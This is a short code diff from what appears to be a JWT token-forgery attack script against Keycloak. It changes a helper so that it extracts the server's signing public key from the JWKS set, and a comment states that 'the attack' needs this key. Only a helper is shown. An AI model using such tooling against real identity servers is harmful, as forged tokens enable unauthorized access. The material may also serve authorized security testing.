@@ -80,7 +80,8 @@ def own_key(token: str, kid: str = "attacker-key") -> str:
 
 
 def public_pem_from_jwks(jwks: dict) -> bytes:
-    key = RSAAlgorithm.from_jwk(json.dumps(jwks["keys"][0]))
+    # Keycloak also publishes an encryption key; the attack needs the key that verifies tokens.
+    key = RSAAlgorithm.from_jwk(json.dumps(next(k for k in jwks["keys"] if k.get("use", "sig") == "sig")))
     return key.public_bytes(serialization.Encoding.PEM, serialization.PublicFormat.SubjectPublicKeyInfo)
 
 
